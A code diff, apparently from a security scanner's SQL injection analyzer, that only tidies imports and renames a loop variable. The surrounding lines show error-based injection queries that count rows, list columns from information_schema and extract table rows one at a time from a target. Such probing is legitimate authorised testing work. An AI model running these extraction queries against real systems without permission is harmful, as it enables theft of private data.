@@ -21,7 +21,15 @@ from analyzers.base import (
     Severity,
 )
 from core.finding_factory import make_finding
-from core.probe_utils import active_allowed, body_of, describe_request, fetch_target, has_testable_input, iter_targets, profile_name
+from core.probe_utils import (
+    active_allowed,
+    body_of,
+    describe_request,
+    fetch_target,
+    has_testable_input,
+    iter_targets,
+    profile_name,
+)
 
 logger = logging.getLogger("shadowscan.analyzers.sqli_schema")
 
@@ -81,7 +89,7 @@ class SqlSchemaProofAnalyzer(BaseAnalyzer):
                 continue
 
             count_text = ""
-            for dbms, payload in error_payloads(f"SELECT COUNT(*) FROM {tables[0]}"):
+            for _dbms, payload in error_payloads(f"SELECT COUNT(*) FROM {tables[0]}"):
                 try:
                     response = await fetch_target(session, target, payload)
                 except Exception:
@@ -146,7 +154,7 @@ class SqlSchemaProofAnalyzer(BaseAnalyzer):
         table = "".join(ch for ch in str(table) if ch.isalnum() or ch in "_-.")
 
         columns: list[str] = []
-        for dbms, payload in error_payloads(f"SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name='{table}'"):
+        for _dbms, payload in error_payloads(f"SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name='{table}'"):
             try:
                 response = await fetch_target(session, target, payload)
             except Exception:
@@ -162,7 +170,7 @@ class SqlSchemaProofAnalyzer(BaseAnalyzer):
         rows: list[str] = []
         for index in range(limit):
             expr = f"SELECT CONCAT_WS('|',{','.join(columns)}) FROM {table} LIMIT {index},1"
-            for dbms, payload in error_payloads(expr):
+            for _dbms, payload in error_payloads(expr):
                 try:
                     response = await fetch_target(session, target, payload)
                 except Exception:
